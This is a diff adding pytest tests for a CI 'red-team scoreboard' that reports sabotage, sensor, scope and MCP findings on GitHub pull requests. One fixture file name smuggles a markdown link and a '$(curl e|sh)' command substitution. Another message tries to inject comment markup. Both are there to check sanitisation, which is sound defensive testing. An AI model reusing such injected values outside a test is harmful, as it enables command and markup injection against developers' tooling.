@@ -9,6 +9,7 @@ import pytest
 
 from factoryline import redteam_bridge as rb
 from factoryline.cli import main as factory_main
+from factoryline import redteam_bridge as rt
 
 
 SAMPLE_FINDINGS = [
@@ -648,3 +649,618 @@ def test_explicit_local_scope():
     ):
         assert rb._scope_ok({"target": value})
     assert not rb._scope_ok({"target": "172.32.0.1"})
+
+
+# --- red-team PR scoreboard ---
+
+
+HEAD = "a" * 40
+NEXT = "b" * 40
+REPO = "octo/shop"
+
+
+def _finding(
+    uri="api/merge.ts", line=41, rule="TSJS-PROTO-004", level="warning", cwe="1321"
+):
+    return {
+        "rule_id": rule,
+        "level": level,
+        "cwe": cwe,
+        "message": "recursive merge without __proto__ guard (prototype pollution)",
+        "uri": uri,
+        "line": line,
+        "snippet": "deepMerge(a, b)",
+        "sha256": f"{uri}:{line}:{rule}",
+    }
+
+
+def _sensors(*findings):
+    return {
+        "schema": "factory.security-sensor-findings.v1",
+        "files_scanned": 6,
+        "findings": list(findings),
+    }
+
+
+CAUGHT = {
+    "activation": {
+        "schema": "factory.first-proof.v1",
+        "marker": "TEST_CAUGHT_BREAK",
+        "demo": False,
+        "subject": {
+            "function": "api/merge.py:merge",
+            "test": "tests/test_merge.py::test_merge",
+            "mutation": {
+                "line": 9,
+                "original": "return a | b",
+                "broken": "return None",
+            },
+        },
+    }
+}
+MISSED = {"activation": {**CAUGHT["activation"], "marker": "HOLLOW_TEST_DETECTED"}}
+SKIPPED = {
+    "schema": "factory.first-proof.skipped.v1",
+    "message": "No eligible pytest test covers a changed function.",
+}
+SCOPE_CLEAR = {
+    "schema": "factory.repository_scope_review.v1",
+    "state": "clear",
+    "blocked_paths": [],
+}
+SCOPE_BLOCKED = {
+    "schema": "factory.repository_scope_review.v1",
+    "state": "blocked",
+    "blocked_paths": ["secret/x"],
+}
+
+
+# --- lanes ---------------------------------------------------------------
+
+
+def test_sabotage_lane_passes_when_a_test_caught_the_break():
+    lane = rt.lane_sabotage(CAUGHT)
+    assert (lane["id"], lane["verdict"], lane["label"]) == (
+        "sabotage",
+        "pass",
+        "caught",
+    )
+    assert (
+        "return None" in lane["detail"]
+        and "tests/test_merge.py::test_merge" in lane["detail"]
+    )
+
+
+def test_sabotage_lane_fails_when_the_test_missed_the_break():
+    lane = rt.lane_sabotage(MISSED)
+    assert (lane["verdict"], lane["label"]) == ("fail", "missed")
+
+
+@pytest.mark.parametrize(
+    "payload",
+    [None, SKIPPED, {"activation": {**CAUGHT["activation"], "demo": True}}, {"x": 1}],
+)
+def test_sabotage_lane_never_reports_a_pass_it_did_not_observe(payload):
+    lane = rt.lane_sabotage(payload)
+    assert lane["verdict"] == "skip"
+    assert lane["label"] == "not checked"
+
+
+def test_sensor_lane_keeps_only_findings_in_changed_files():
+    report = _sensors(_finding(), _finding(uri="vendor/old.ts"))
+    lane, findings = rt.lane_sensors(report, ["api/merge.ts", "README.md"])
+    assert [f["uri"] for f in findings] == ["api/merge.ts"]
+    assert (lane["verdict"], lane["label"]) == ("fail", "1 finding")
+
+
+def test_sensor_lane_is_clean_with_no_findings_and_skipped_without_a_report():
+    lane, findings = rt.lane_sensors(_sensors(), ["web/app.ts"])
+    assert (lane["verdict"], lane["label"], findings) == ("pass", "clean", [])
+    assert rt.lane_sensors(None, ["web/app.ts"])[0]["verdict"] == "skip"
+
+
+def test_sensor_lane_says_not_applicable_when_no_sensor_language_changed():
+    lane, _ = rt.lane_sensors(_sensors(), ["factoryline/cli.py", "docs/x.md"])
+    assert (lane["verdict"], lane["label"]) == ("skip", "no sensor languages changed")
+
+
+def test_scope_lane_maps_clear_and_blocked():
+    assert rt.lane_scope(SCOPE_CLEAR)["verdict"] == "pass"
+    blocked = rt.lane_scope(SCOPE_BLOCKED)
+    assert blocked["verdict"] == "fail" and "secret/x" in blocked["detail"]
+    assert rt.lane_scope(None)["verdict"] == "skip"
+
+
+# --- scoreboard ----------------------------------------------------------
+
+
+def _board(findings, *, previous=None, blocking=False, head=HEAD, sabotage=CAUGHT):
+    changed = [f["uri"] for f in findings] or ["a.ts"]
+    lanes = [
+        rt.lane_sabotage(sabotage),
+        rt.lane_sensors(_sensors(*findings), changed)[0],
+        rt.lane_scope(SCOPE_CLEAR),
+    ]
+    return rt.build_scoreboard(
+        lanes,
+        findings,
+        repo=REPO,
+        head_sha=head,
+        pr=812,
+        previous=previous,
+        blocking=blocking,
+    )
+
+
+def test_scoreboard_headline_counts_findings_and_is_advisory_by_default():
+    state = _board([_finding()])
+    assert state["status"] == "attention"
+    assert state["mode"] == "advisory"
+    body = rt.render_scoreboard(state)
+    assert body.startswith(rt.MARKER)
+    assert "1 to fix" in body
+    assert "advisory: this does not block merging" in body.lower()
+
+
+def test_scoreboard_is_clear_when_every_lane_passes():
+    state = _board([])
+    assert state["status"] == "clear"
+    assert "All lanes pass" in rt.render_scoreboard(state)
+
+
+def test_finding_row_links_to_the_exact_line_and_gives_a_fix_and_a_jump_command():
+    body = rt.render_scoreboard(_board([_finding()]))
+    assert f"https://github.com/{REPO}/blob/{HEAD}/api/merge.ts#L41" in body
+    assert "__proto__" in body  # fix hint for CWE-1321
+    assert "gh pr checkout 812 && code -g api/merge.ts:41" in body
+
+
+def test_unknown_rule_falls_back_to_a_cwe_link():
+    finding = _finding(rule="NEW-RULE-9", cwe="999")
+    body = rt.render_scoreboard(_board([finding]))
+    assert "https://cwe.mitre.org/data/definitions/999.html" in body
+
+
+def test_state_round_trips_through_the_rendered_comment():
+    state = _board([_finding()])
+    assert rt.parse_state(rt.render_scoreboard(state))["findings"] == state["findings"]
+    assert rt.parse_state("no marker here") is None
+    assert (
+        rt.parse_state(rt.MARKER + "\n<!-- factory-redteam-state:not-base64! -->")
+        is None
+    )
+
+
+def test_findings_gone_since_the_last_push_are_reported_as_fixed():
+    first = _board(
+        [
+            _finding(),
+            _finding(
+                uri="lib/run.ts", line=9, rule="TSJS-SHELL-003", level="error", cwe="78"
+            ),
+        ]
+    )
+    second = _board(
+        [_finding()], previous=rt.parse_state(rt.render_scoreboard(first)), head=NEXT
+    )
+    assert [f["uri"] for f in second["fixed"]] == ["lib/run.ts"]
+    body = rt.render_scoreboard(second)
+    assert "1 fixed since last push" in body
+    assert "~~lib/run.ts:9~~" in body and NEXT[:7] in body
+
+
+def test_untrusted_text_cannot_break_the_comment_markup():
+    evil = _finding(uri="a|b.ts", line=3)
+    evil["message"] = "x | y <!-- factory-redteam-state:AAAA --> `z`"
+    state = _board([evil])
+    body = rt.render_scoreboard(state)
+    assert body.count("<!--") == 2  # only our marker and our state line open comments
+    assert rt.parse_state(body)["findings"] == state["findings"]
+    assert "a\\|b.ts" in body
+
+
+def test_blocking_mode_fails_only_on_failed_lanes():
+    assert rt.exit_code(_board([_finding()], blocking=True)) == 1
+    assert rt.exit_code(_board([_finding()], blocking=False)) == 0
+    assert rt.exit_code(_board([], blocking=True)) == 0
+
+
+# --- check runs ----------------------------------------------------------
+
+
+def test_check_runs_one_per_lane_with_advisory_neutral_conclusion_and_annotations():
+    runs = rt.check_runs(_board([_finding()]))
+    names = [run["name"] for run in runs]
+    assert names == [
+        "Red team / sabotage",
+        "Red team / security sensors",
+        "Red team / scope",
+    ]
+    sensors = runs[1]
+    assert sensors["head_sha"] == HEAD and sensors["status"] == "completed"
+    assert sensors["conclusion"] == "neutral"
+    note = sensors["output"]["annotations"][0]
+    assert (note["path"], note["start_line"], note["annotation_level"]) == (
+        "api/merge.ts",
+        41,
+        "warning",
+    )
+    assert runs[0]["conclusion"] == "success"
+
+
+def test_blocking_check_runs_fail_and_unchecked_lanes_are_neutral_not_skipped():
+    runs = rt.check_runs(_board([_finding()], blocking=True, sabotage=None))
+    assert runs[1]["conclusion"] == "failure"
+    assert runs[0]["conclusion"] == "neutral"  # "skipped" would read as passed
+
+
+def test_strict_mode_fails_lanes_that_should_have_run_but_not_ones_that_do_not_apply():
+    lanes = [
+        rt.lane_sabotage(None),
+        rt.lane_sensors(_sensors(), ["docs/x.md"])[0],
+        rt.lane_scope(SCOPE_CLEAR),
+    ]
+    strict = rt.build_scoreboard(lanes, [], repo=REPO, head_sha=HEAD, pr=1, strict=True)
+    runs = rt.check_runs(strict)
+    assert [r["conclusion"] for r in runs] == ["failure", "skipped", "success"]
+    assert rt.exit_code(strict) == 1
+    assert "Strict" in rt.render_scoreboard(strict)
+    relaxed = rt.build_scoreboard(lanes, [], repo=REPO, head_sha=HEAD, pr=1)
+    assert rt.exit_code(relaxed) == 0
+
+
+def test_today_uses_the_scoreboard_to_tell_unchecked_from_findings():
+    prs = [
+        _pr(
+            7,
+            "t",
+            {"sabotage": "NEUTRAL", "security sensors": "SUCCESS", "scope": "SUCCESS"},
+        )
+    ]
+    board = _board([], sabotage=None)
+    rows = rt.today_rows(prs, boards={7: board})
+    assert rows[0]["state"] == "unchecked"
+    assert "not checked" in rt.render_today(rows, login="me")
+
+
+# --- publishing through gh -----------------------------------------------
+
+
+class FakeGh:
+    def __init__(self, comments=None):
+        self.calls = []
+        self.comments = comments or []
+
+    def __call__(self, argv, *, cwd=None, stdin=None):
+        self.calls.append((argv, stdin))
+        if (
+            argv[:2] == ["gh", "api"]
+            and argv[-1].endswith("/comments")
+            and "--paginate" in argv
+        ):
+            return 0, json.dumps(self.comments), ""
+        return 0, json.dumps({"id": 99, "html_url": "https://example.test/c"}), ""
+
+
+def test_publish_creates_one_sticky_comment_and_check_runs():
+    gh = FakeGh()
+    result = rt.publish(_board([_finding()]), gh)
+    posted = [
+        c
+        for c in gh.calls
+        if c[0][-1] == f"repos/{REPO}/issues/812/comments" and "--paginate" not in c[0]
+    ]
+    assert len(posted) == 1
+    assert json.loads(posted[0][1])["body"].startswith(rt.MARKER)
+    assert sum("check-runs" in c[0][-1] for c in gh.calls) == 3
+    assert result["comment"] == "created"
+
+
+def test_publish_updates_the_existing_bot_comment_and_reads_its_state():
+    old = rt.render_scoreboard(_board([_finding(uri="lib/run.ts", line=9)]))
+    gh = FakeGh(
+        [
+            {"id": 7, "user": {"login": "someone"}, "body": old},
+            {"id": 8, "user": {"login": "github-actions[bot]"}, "body": old},
+        ]
+    )
+    assert rt.previous_state(REPO, 812, gh)["findings"][0]["uri"] == "lib/run.ts"
+    rt.publish(_board([_finding()]), gh)
+    assert any(
+        c[0][:4] == ["gh", "api", "-X", "PATCH"]
+        and c[0][-1].endswith("/issues/comments/8")
+        for c in gh.calls
+    )
+
+
+# --- today board ---------------------------------------------------------
+
+
+def _pr(number, title, conclusions):
+    rollup = [
+        {
+            "__typename": "CheckRun",
+            "name": f"Red team / {lane}",
+            "status": "COMPLETED",
+            "conclusion": c,
+        }
+        for lane, c in conclusions.items()
+    ]
+    return {
+        "number": number,
+        "title": title,
+        "url": f"https://github.com/{REPO}/pull/{number}",
+        "statusCheckRollup": rollup,
+    }
+
+
+def test_today_board_orders_prs_that_need_a_fix_first():
+    prs = [
+        _pr(
+            809,
+            "booking calendar",
+            {"sabotage": "SUCCESS", "security sensors": "SUCCESS", "scope": "SUCCESS"},
+        ),
+        _pr(
+            812,
+            "merge helper",
+            {"sabotage": "SUCCESS", "security sensors": "NEUTRAL", "scope": "SUCCESS"},
+        ),
+        _pr(805, "retry budget", {}),
+    ]
+    rows = rt.today_rows(prs)
+    assert [r["number"] for r in rows] == [812, 805, 809]
+    assert [r["state"] for r in rows] == ["fix", "waiting", "ready"]
+    text = rt.render_today(rows, login="me", top=_finding(), top_pr=812)
+    assert "#812" in text and "fix first" in text
+    assert "gh pr checkout 812 && code -g api/merge.ts:41" in text
+
+
+def test_today_board_with_no_open_prs_says_so():
+    assert "No open pull requests" in rt.render_today([], login="me")
+
+
+# --- workflows -----------------------------------------------------------
+
+
+def _workflow(text):
+    yaml = pytest.importorskip("yaml")
+    return yaml.safe_load(text)
+
+
+def test_redteam_workflow_is_pinned_least_privilege_and_skips_forks():
+    from pathlib import Path
+
+    path = Path(__file__).resolve().parents[1] / ".github/workflows/factory-redteam.yml"
+    text = path.read_text(encoding="utf-8")
+    flow = _workflow(text)
+    assert flow["permissions"] == {
+        "contents": "read",
+        "pull-requests": "write",
+        "checks": "write",
+    }
+    job = flow["jobs"]["scoreboard"]
+    assert "fork == false" in job["if"]
+    uses = [step["uses"] for step in job["steps"] if "uses" in step]
+    assert uses and all(len(u.split("@", 1)[1]) == 40 for u in uses)
+    assert "factory github redteam run" in text and "--publish" in text
+    assert (
+        "FACTORY_REDTEAM_BLOCKING == 'true'" in text
+    )  # advisory unless the repo opts in
+
+
+def test_generated_first_run_workflow_is_valid_and_pinned():
+    from factoryline.app_builder import WORKFLOW_PATH, first_run_files
+
+    flow = _workflow(
+        first_run_files("app", factory_spec="factoryline-code-factory==1.0")[
+            WORKFLOW_PATH
+        ]
+    )
+    job = flow["jobs"]["first-run"]
+    assert flow["permissions"] == {"contents": "read", "pull-requests": "write"}
+    uses = [step["uses"] for step in job["steps"] if "uses" in step]
+    assert all(len(u.split("@", 1)[1]) == 40 for u in uses)
+    assert job["steps"][-1]["if"] == "steps.tests.outcome == 'failure'"
+
+
+# --- RED-TEAM MCP lane ---------------------------------------------------
+
+MCP_REPORT = {
+    "state": "OK",
+    "tool": "job_report",
+    "result": {
+        "status": "DONE",
+        "tier": "pro",
+        "target": "http://127.0.0.1:8000",
+        "findings": [
+            {
+                "severity": "HIGH",
+                "title": "Weak cookie flags",
+                "exposure_effect": "XSS lifts session token",
+                "fix": "HttpOnly; Secure; SameSite=Lax",
+                "reproduce": "curl -sI http://127.0.0.1:8000/login",
+            },
+            {
+                "severity": "LOW",
+                "title": "Server banner",
+                "attention": "NEED ATTENTION: upgrade for fix vectors",
+            },
+        ],
+    },
+}
+
+
+def test_mcp_lane_maps_a_finished_brief_to_findings_with_fixes():
+    lane, findings = rt.lane_mcp(MCP_REPORT)
+    assert (lane["id"], lane["verdict"], lane["label"]) == ("mcp", "fail", "2 findings")
+    assert findings[0]["level"] == "error" and findings[0]["source"] == "mcp"
+    assert findings[0]["fix"] == "HttpOnly; Secure; SameSite=Lax"
+    assert findings[1]["fix"].startswith("NEED ATTENTION")
+
+
+@pytest.mark.parametrize(
+    "report,why",
+    [
+        (None, "did not run"),
+        ({"state": "NOT_WIRED"}, "factory redteam wire"),
+        ({"state": "UNREACHABLE", "detail": "refused"}, "UNREACHABLE"),
+        ({"state": "OK", "result": {"status": "RUNNING", "findings": []}}, "RUNNING"),
+        (
+            {"state": "OK", "result": {"status": "DONE", "findings": ["x"]}},
+            "incomplete",
+        ),
+    ],
+)
+def test_mcp_lane_never_passes_without_a_finished_structured_brief(report, why):
+    lane, findings = rt.lane_mcp(report)
+    assert lane["verdict"] == "skip" and findings == []
+    assert why.lower() in lane["detail"].lower()
+
+
+def test_mcp_lane_is_clean_when_the_finished_brief_has_no_findings():
+    lane, _ = rt.lane_mcp({"state": "OK", "result": {"status": "DONE", "findings": []}})
+    assert (lane["verdict"], lane["label"]) == ("pass", "clean")
+
+
+def test_mcp_findings_render_fix_and_reproduce_and_get_their_own_check_run():
+    lane, mcp_findings = rt.lane_mcp(MCP_REPORT)
+    lanes = [
+        rt.lane_sabotage(CAUGHT),
+        rt.lane_sensors(_sensors(), ["a.ts"])[0],
+        rt.lane_scope(SCOPE_CLEAR),
+        lane,
+    ]
+    state = rt.build_scoreboard(lanes, mcp_findings, repo=REPO, head_sha=HEAD, pr=812)
+    body = rt.render_scoreboard(state)
+    assert "Weak cookie flags" in body and "HttpOnly; Secure; SameSite=Lax" in body
+    assert "`curl -sI http://127.0.0.1:8000/login`" in body
+    runs = rt.check_runs(state)
+    assert (
+        runs[-1]["name"] == "Red team / red-team mcp"
+        and runs[-1]["conclusion"] == "neutral"
+    )
+    assert "annotations" not in runs[-1]["output"]  # no file/line to annotate
+    assert rt.parse_state(body)["findings"] == state["findings"]
+
+
+def test_findings_are_ranked_high_first_and_today_lanes_keep_a_fixed_order():
+    _, mcp_findings = rt.lane_mcp(MCP_REPORT)
+    state = _board([_finding()] + mcp_findings)
+    assert [f["level"] for f in state["findings"]] == ["error", "warning", "note"]
+    rows = rt.today_rows(
+        [
+            _pr(
+                1,
+                "t",
+                {"red-team mcp": "SUCCESS", "sabotage": "SUCCESS", "scope": "SUCCESS"},
+            )
+        ]
+    )
+    line = rt.render_today(rows, login="me").splitlines()[2]
+    assert line.index("sabotage") < line.index("scope") < line.index("red-team mcp")
+    assert "Server banner: Server banner" not in rt.render_scoreboard(state)
+
+
+# --- review fixes --------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "result",
+    [
+        {"findings": []},
+        {"status": "TIMEOUT", "findings": []},
+        {"status": "CANCELLED", "findings": []},
+    ],
+)
+def test_mcp_lane_requires_an_explicit_done_status(result):
+    lane, _ = rt.lane_mcp({"state": "OK", "result": result})
+    assert lane["verdict"] == "skip"
+
+
+def test_findings_from_a_lane_that_did_not_run_are_not_marked_fixed():
+    _, mcp_findings = rt.lane_mcp(MCP_REPORT)
+    first = _board([_finding()] + mcp_findings)
+    skipped_mcp, _ = rt.lane_mcp(None)
+    lanes = [
+        rt.lane_sabotage(CAUGHT),
+        rt.lane_sensors(_sensors(_finding()), ["api/merge.ts"])[0],
+        rt.lane_scope(SCOPE_CLEAR),
+        skipped_mcp,
+    ]
+    second = rt.build_scoreboard(
+        lanes,
+        [_finding()],
+        repo=REPO,
+        head_sha=NEXT,
+        pr=812,
+        previous=rt.parse_state(rt.render_scoreboard(first)),
+    )
+    assert second["fixed"] == []
+
+
+def test_sensor_lane_is_not_clean_when_some_changed_files_were_not_scanned():
+    report = {**_sensors(), "files_scanned": 1}
+    lane, _ = rt.lane_sensors(report, ["a.ts", "b.ts"])
+    assert lane["verdict"] == "skip"
+
+
+def test_hostile_file_names_get_no_jump_command_and_cannot_break_links():
+    evil = _finding(uri="x](http://evil)$(curl e|sh) @octo.ts", line=2)
+    body = rt.render_scoreboard(_board([evil]))
+    assert "code -g" not in body
+    assert "](http://evil)" not in body
+    assert "@octo" not in body
+
+
+def test_report_only_updates_own_comment_and_preserves_summary(tmp_path):
+    comment = {"id": 5, "body": rt.MARKER, "user": {"login": rt.BOT_LOGIN}}
+    gh = FakeGh([dict(comment, user={"login": "somebody"}), comment])
+    comments = rt.list_comments(gh, REPO, 12)
+    assert rt.find_sticky(comments, rt.MARKER) == comment
+    assert (
+        rt.upsert_sticky_comment(gh, REPO, 12, rt.MARKER, rt.MARKER, comments=comments)
+        == "unchanged"
+    )
+    assert len(gh.calls) == 1
+    rt.create_check_run(gh, REPO, {"name": "Proof"})
+    assert gh.calls[-1][0][-1] == f"repos/{REPO}/check-runs"
+    assert json.loads(gh.calls[-1][1]) == {"name": "Proof"}
+    with pytest.raises(rt.GitHubCommandError, match="non-JSON"):
+        rt.gh_json(lambda *a, **kw: (0, "oops", ""), ["api", "user"])
+    summary = tmp_path / "summary.md"
+    summary.write_text("Tests\n", encoding="utf8")
+    assert rt.append_step_summary("Proof", str(summary))
+    assert summary.read_text(encoding="utf8") == "Tests\nProof\n"
+
+
+def test_incomplete_checks_and_untrusted_display_values():
+    assert rt.lane_sabotage({"activation": {"demo": True}})["verdict"] == "skip"
+    lane, items = rt.lane_mcp(
+        {"state": "OK", "result": {"status": "DONE", "findings": [None]}}
+    )
+    assert lane["verdict"] == "skip" and items == []
+    assert rt.md_cell("[x]@a\n|") == r"&#91;x&#93;&#64;a \|"
+    assert rt.md_code("x" + chr(96) + "\ny") == "x' y"
+    assert rt.fix_hint({"fix": "<fix>"}) == "&lt;fix&gt;"
+    assert (
+        rt.jump_command(42, "src/file.py", 5)
+        == "gh pr checkout 42 && code -g src/file.py:5"
+    )
+    state = _board([])
+    assert rt.parse_state(rt.MARKER + "\n" + rt.encode_state(state)) == state
+
+
+def test_load_today_ignores_unrelated_checks_and_cancelled_is_not_ready():
+    pr = _pr(19, "Demo", {"scope": "CANCELLED"})
+    pr["statusCheckRollup"].append({"name": "other", "conclusion": "NEUTRAL"})
+    rows = rt.today_rows([pr])
+    assert rows[0]["state"] == "unchecked"
+    responses = iter([{"login": "me"}, {"nameWithOwner": REPO}, [pr]])
+
+    def run(argv, **kw):
+        return 0, json.dumps(next(responses)), ""
+
+    actual = rt.load_today(run)
+    assert actual == rt.render_today(rows, login="me")
+    assert "not checked" in actual
